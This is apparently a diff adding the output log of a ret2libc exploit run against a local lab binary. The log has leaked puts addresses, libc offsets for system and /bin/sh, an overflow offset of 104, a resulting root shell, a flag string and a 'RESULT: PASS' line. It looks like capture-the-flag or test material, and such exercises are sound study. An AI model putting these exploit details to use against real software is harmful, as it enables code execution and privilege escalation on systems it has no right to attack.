@@ -1,0 +1,23 @@
+[*] puts@plt   = 0x8048460
+[*] puts@got   = 0x804a018
+[*] main       = 0x8048618
+[*] 运行时 libc = /lib/i386-linux-gnu/libc.so.6  buildid=58f6b11fe30184d7392a95ffb12daf4c898660fb
+[*]   puts   +0x73290   system +0x48180   /bin/sh +0x1bd0d5
+[*] 尝试阶段2 offset=104
+[x] Starting local process '/root/lab2/targets/ex2a/ret2libc3'
+[+] Starting local process '/root/lab2/targets/ex2a/ret2libc3': pid 9365
+[*] 泄漏 puts=0xf7d81290  ->  libc base=0xf7d0e000
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 14B
+[x] Receiving all data: 53B
+[+] Receiving all data: Done (53B)
+[*] Process '/root/lab2/targets/ex2a/ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 9365)
+R2L3_PWNED_42
+uid=0(root) gid=0(root) groups=0(root)
+
+
+==== 结论 ====
+两次劫持成功，system('/bin/sh') 生效 : True
+阶段2 实际偏移 = 104
+RESULT: PASS
